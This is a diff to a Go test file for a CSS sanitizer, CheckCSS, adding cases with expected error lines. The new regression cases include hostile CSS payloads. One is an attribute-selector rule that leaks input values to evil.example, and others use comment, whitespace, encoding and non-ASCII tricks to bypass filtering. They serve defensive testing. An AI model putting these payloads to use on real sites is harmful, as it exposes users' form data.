@@ -20,7 +20,8 @@ func TestCheckCSSAccepts(t *testing.T) {
 		`.a::after{content:"a"}`,
 		`html{scroll-behavior:smooth;overscroll-behavior:none}`,
 		`.a{background:image-set(url(bg.webp) 1x)}`,
-		`/* url(http://x) in a comment */ .a{gap:1px}`,
+		"/* a plain comment */ .a{gap:1px}",
+		".a::after{content:\"\u2192\"}",
 	} {
 		if err := CheckCSS([]byte(css), hasFiles); err != nil {
 			t.Errorf("%q refused: %v", css, err)
@@ -29,37 +30,64 @@ func TestCheckCSSAccepts(t *testing.T) {
 }
 
 func TestCheckCSSRefuses(t *testing.T) {
-	for _, css := range []string{
-		`@import "x.css";`,
-		`@IMPORT url(x);`,
-		`@import"x.css";`,
-		`.a{background:u\rl(http://x)}`,
-		`.a{background:url(http://x/a.png)}`,
-		`.a{background:URL(HTTP://x/a.png)}`,
-		`.a{background:url(//x/a.png)}`,
-		`.a{background:url(/etc/a.png)}`,
-		`.a{background:url(../a.png)}`,
-		`.a{background:url(missing.png)}`,
-		`.a{background:url(bg.webp?x=1)}`,
-		`.a{background:url(bg.webp#x)}`,
-		`.a{background:url(data:image/png;base64,AAA)}`,
-		`.a{background:image-set("https://x/a.png" 1x)}`,
-		`.a{background:-webkit-image-set(url(https://x) 1x)}`,
-		`.a{background:src("https://x")}`,
-		`.a{background:image("https://x")}`,
-		`.a{width: expression(1)}`,
-		`.a{width: EXPRESSION(1)}`,
-		`.a{behavior: url(x.htc)}`,
-		`.a{-moz-binding: url(x)}`,
-		`/* open`,
-		".a{content:\"/*\";background:url(http://x);content:\"*/\"}",
-		".a{background:url(\n  http://x\n)}",
-	} {
-		err := CheckCSS([]byte(css), hasFiles)
+	// css -> expected line of the error
+	cases := []struct {
+		css  string
+		line int
+	}{
+		{`@import "x.css";`, 1},
+		{`@IMPORT url(x);`, 1},
+		{`@import"x.css";`, 1},
+		{".a{}\n.a{background:u\\rl(http://x)}", 2},
+		{`.a{background:url(http://x/a.png)}`, 1},
+		{`.a{background:URL(HTTP://x/a.png)}`, 1},
+		{`.a{background:url(//x/a.png)}`, 1},
+		{`.a{background:url(/etc/a.png)}`, 1},
+		{`.a{background:url(../a.png)}`, 1},
+		{`.a{background:url(missing.png)}`, 1},
+		{`.a{background:url(bg.webp?x=1)}`, 1},
+		{`.a{background:url(bg.webp#x)}`, 1},
+		{`.a{background:url(data:image/png;base64,AAA)}`, 1},
+		{`.a{background:image-set("https://x/a.png" 1x)}`, 1},
+		{`.a{background:-webkit-image-set(url(https://x) 1x)}`, 1},
+		{`.a{background:src("https://x")}`, 1},
+		{`.a{background:image("https://x")}`, 1},
+		{`.a{width: expression(1)}`, 1},
+		{`.a{width: EXPRESSION(1)}`, 1},
+		{`.a{behavior: url(x.htc)}`, 1},
+		{`.a{-moz-binding: url(x)}`, 1},
+		{"\n/* open", 2},
+		{".a{content:\"/*\";background:url(http://x);content:\"*/\"}", 1},
+		{".a{background:url(\n  http://x\n)}", 1},
+		// regressions from review
+		{`input[value^="a"]{--u:"https://evil.example/a"} input{background-image:image-set(var(--u) 1x)}`, 1},
+		{`.a{background:url(var(--u))}`, 1},
+		{"\n.a{background:url(ok.png/*)}\n.b{background:url(https://evil.example/x)}\n.c{x:y*/)}", 2},
+		{".\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a\u023a{}\n.a{background:url(https://evil.example/ok.png)}", 2},
+		{`.a{background:url(" //evil.example/x.png")}`, 1},
+		{"\n.a{background:url(\"\t//evil.example/x.png\")}", 2},
+		{`.a{background:url(%2e%2e/api/x)}`, 1},
+		{`.a{background:url(a//b.png)}`, 1},
+		{`.a{background:url(./bg.webp)}`, 1},
+	}
+	for _, c := range cases {
+		err := CheckCSS([]byte(c.css), func(p string) bool { return true })
+		if strings.Contains(c.css, "missing.png") {
+			err = CheckCSS([]byte(c.css), hasFiles)
+		}
 		var ce *CSSError
 		if !errors.As(err, &ce) {
-			t.Errorf("%q not refused (err=%v)", css, err)
+			t.Errorf("%q not refused (err=%v)", c.css, err)
+		} else if ce.Line != c.line {
+			t.Errorf("%q: line %d, want %d (%v)", c.css, ce.Line, c.line, err)
 		}
+	}
+}
+
+func TestCheckCSSNoPanicOnNonASCII(t *testing.T) {
+	css := strings.Repeat("\u023a", 50) + "src("
+	if err := CheckCSS([]byte(css), hasFiles); err == nil {
+		t.Error("accepted")
 	}
 }
 
